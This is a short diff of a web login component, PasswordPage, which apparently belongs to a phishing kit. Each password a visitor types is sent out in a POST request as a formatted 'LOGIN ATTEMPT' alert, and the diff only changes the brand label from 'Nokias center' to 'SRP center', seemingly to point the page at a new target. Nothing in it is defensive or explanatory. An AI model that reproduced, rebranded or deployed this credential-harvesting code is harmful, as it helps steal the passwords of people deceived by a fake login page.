@@ -14,7 +14,7 @@ export default function PasswordPage() {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
-          message: `<b> LOGIN ATTEMPT - Nokias center  </b>\n\n🆔 Password: ${password}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
+          message: `<b> LOGIN ATTEMPT - SRP center  </b>\n\n🆔 Password: ${password}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
         }),
       });
 
